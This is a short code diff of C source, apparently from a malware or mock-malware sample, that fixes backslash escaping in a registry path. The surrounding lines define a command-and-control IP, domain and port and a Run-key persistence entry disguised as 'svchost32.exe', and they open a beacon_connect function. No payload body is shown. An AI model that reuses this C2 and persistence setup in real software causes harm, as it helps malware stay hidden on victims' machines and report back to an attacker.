@@ -11,7 +11,7 @@ static const char *C2_IP     = "203.0.113.42";
 static const char *C2_DOMAIN = "c2.malware-sample.test";
 static const int   C2_PORT   = 4444;
 
-static const char *REG_PATH  = "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\SvcHost32";
+static const char *REG_PATH  = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\SvcHost32";
 static const char *REG_VALUE = "C:\\Windows\\System32\\svchost32.exe";
 
 int beacon_connect(void) {
